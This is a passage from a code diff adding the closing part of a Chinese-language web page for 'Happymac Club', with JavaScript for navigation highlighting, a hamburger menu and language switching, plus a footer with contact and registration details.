+            console.error('获取图片失败:', err);
+      // 发生错误时也确保初始化语言
+      initLanguage();
+            createGameCards();
+      createSmallGameCards();
+            createToolCards();
+        });
+    </script>
+    
+    <script>
+        // 改进的导航栏高亮切换功能
+    document.addEventListener('DOMContentLoaded', function () {
+            const navLinks = document.querySelectorAll('.nav-link');
+            const sections = document.querySelectorAll('h2[id]');
+            const homeLink = document.querySelector('.nav-link[href="index.html"]');
+            
+            // 点击导航链接时切换高亮
+            navLinks.forEach(link => {
+        link.addEventListener('click', function () {
+                    navLinks.forEach(l => l.classList.remove('active'));
+                    this.classList.add('active');
+                });
+            });
+            
+            // 为了确保工具下载部分能够正确高亮，添加更精确的交叉观察器
+            const observerOptions = {
+                root: null,
+                rootMargin: "-80px 0px 0px 0px", // 调整顶部边距，考虑固定导航栏高度
+                threshold: 0.1 // 当目标元素10%进入视口时触发
+            };
+            
+            const observer = new IntersectionObserver((entries) => {
+                entries.forEach(entry => {
+                    // 当元素进入视口时
+                    if (entry.isIntersecting) {
+                        const id = entry.target.getAttribute('id');
+                        
+                        // 如果不是滚动到顶部，则更新导航高亮
+                        if (window.scrollY > 100) {
+                            navLinks.forEach(link => {
+                                link.classList.remove('active');
+                                if (link.getAttribute('href') === `#${id}`) {
+                                    link.classList.add('active');
+                                }
+                            });
+                        }
+                    }
+                });
+            }, observerOptions);
+            
+            // 监视所有具有id的h2标题
+            sections.forEach(section => {
+                observer.observe(section);
+            });
+            
+            // 监听滚动到顶部的情况，单独处理首页高亮
+      window.addEventListener('scroll', function () {
+                if (window.scrollY < 100) {
+                    navLinks.forEach(link => link.classList.remove('active'));
+                    homeLink.classList.add('active');
+                }
+            });
+            
+            // 页面加载时，根据初始滚动位置设置高亮状态
+            setTimeout(() => {
+                if (window.scrollY < 100) {
+                    navLinks.forEach(link => link.classList.remove('active'));
+                    homeLink.classList.add('active');
+                } else {
+                    // 触发一次滚动事件，以设置正确的高亮
+                    window.dispatchEvent(new Event('scroll'));
+                }
+            }, 100);
+        });
+    </script>
+    
+    <script>
+        // 汉堡菜单点击事件
+    document.addEventListener('DOMContentLoaded', function () {
+            const hamburgerMenu = document.querySelector('.hamburger-menu');
+            const navList = document.querySelector('.nav-list');
+            
+      hamburgerMenu.addEventListener('click', function () {
+                this.classList.toggle('active');
+                navList.classList.toggle('active');
+            });
+            
+            // 点击导航链接后关闭菜单
+            const navLinks = document.querySelectorAll('.nav-link');
+            navLinks.forEach(link => {
+        link.addEventListener('click', function () {
+                    hamburgerMenu.classList.remove('active');
+                    navList.classList.remove('active');
+                });
+            });
+
+            // 添加语言切换按钮的点击事件
+            document.querySelectorAll('.lang-btn').forEach(btn => {
+                btn.addEventListener('click', function () {
+                    const lang = this.getAttribute('data-lang');
+                    // 检查是否包含"zh"而不是严格等于"zh-CN"
+                    switchLanguage(lang.includes('zh') ? 'zh' : 'en');
+                });
+            });
+        });
+    </script>
+    
+    <!-- 页脚 -->
+    <footer id="about" class="footer">
+        <div class="footer-container">
+            <div class="footer-links">
+                <a href="privacy.html" class="footer-link" target="_blank">隐私政策</a>
+                <a href="mailto:2790751195@qq.com" class="footer-link">联系我们</a>
+            </div>
+            <div class="footer-copyright">
+                © 2025 Happymac Club 版权所有<br>
+                粤ICP备2025383168号
+            </div>
+        </div>
+    </footer>
+
+</body>
+
+</html>
